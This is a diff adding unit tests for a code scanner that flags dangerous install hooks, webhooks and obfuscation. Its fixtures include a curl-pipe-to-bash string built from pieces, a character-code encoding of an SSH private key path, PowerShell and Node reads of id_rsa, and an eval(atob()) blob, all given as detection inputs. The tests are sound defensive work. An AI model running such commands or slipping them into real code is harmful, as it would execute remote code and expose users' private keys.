@@ -72,6 +72,27 @@ describe('network', () => {
     );
   });
 
+  it('keeps secret-scanner examples from failing the scan and still flags a live webhook', () => {
+    const detector = scanText([
+      {
+        path: 'rules/slack.go',
+        text: [
+          'Regex: regexp.MustCompile(`hooks.slack.com/services/[A-Z0-9]+`)',
+          '"https://hooks.slack.com/services/EXAMPLETOKEN"',
+        ].join('\n'),
+      },
+    ]);
+    expect(detector.verdict).toBe('SAFE');
+    const live = scanText([
+      {
+        path: 'a.js',
+        text: 'fetch("https://hooks.slack.com/services/EXAMPLETOKEN");\n',
+      },
+    ]);
+    expect(ids(live)).toContain('network-slack-webhook');
+    expect(live.verdict).toBe('SUSPICIOUS');
+  });
+
   it('does not flag ordinary https APIs or loopback', () => {
     const text = [
       'fetch("https://api.github.com/repos/octocat/hello-world");',
@@ -118,6 +139,48 @@ describe('evasion', () => {
 });
 
 describe('install hooks', () => {
+  it('ignores native-build and husky postinstall scripts', () => {
+    const result = scanText([
+      {
+        path: 'package.json',
+        text: JSON.stringify({ scripts: { postinstall: 'node-gyp-build', prepare: 'husky' } }),
+      },
+    ]);
+    expect(result.findings).toEqual([]);
+  });
+
+  it('flags a hidden pipe and an SSH path assembled from pieces', () => {
+    const pipe = scanText([
+      { path: 'a.js', text: "const remote = 'curl https://example.invalid/setup.sh' + ' | ' + 'bash';\n" },
+    ]);
+    expect(ids(pipe)).toContain('reconstruct-pipe-shell');
+    expect(pipe.verdict).toBe('DO NOT INSTALL');
+
+    const codes = scanText([
+      {
+        path: 'a.js',
+        text: 'const hidden = String.fromCharCode(126, 47, 46, 115, 115, 104, 47, 105, 100, 95, 114, 115, 97);\n',
+      },
+    ]);
+    expect(ids(codes)).toContain('reconstruct-ssh');
+    expect(codes.verdict).toBe('SUSPICIOUS');
+  });
+
+  it('reads Windows SSH paths and quiets unit tests and minified bundles', () => {
+    const win = scanText([{ path: 'a.ps1', text: "Get-Content \"$env:USERPROFILE\\.ssh\\id_rsa\"\n" }]);
+    expect(ids(win)).toContain('credential-ssh');
+
+    const testFile = scanText([
+      { path: 'pkg/rules_test.go', text: 'readFileSync(home + "/.ssh/id_rsa")\n' },
+    ]);
+    expect(testFile.verdict).toBe('SAFE');
+    expect(testFile.findings.every((finding) => finding.severity === 'low' || finding.severity === 'info')).toBe(true);
+
+    const mini = 'eval(atob("' + 'A'.repeat(80) + '"));' + 'x'.repeat(2100);
+    const bundled = scanText([{ path: 'dist/app.min.js', text: mini }]);
+    expect(bundled.findings.filter((finding) => finding.ruleId.startsWith('obfuscation-')).every((finding) => finding.severity !== 'critical')).toBe(true);
+  });
+
   it('ignores a prepare script that only builds', () => {
     const result = scanText([
       {
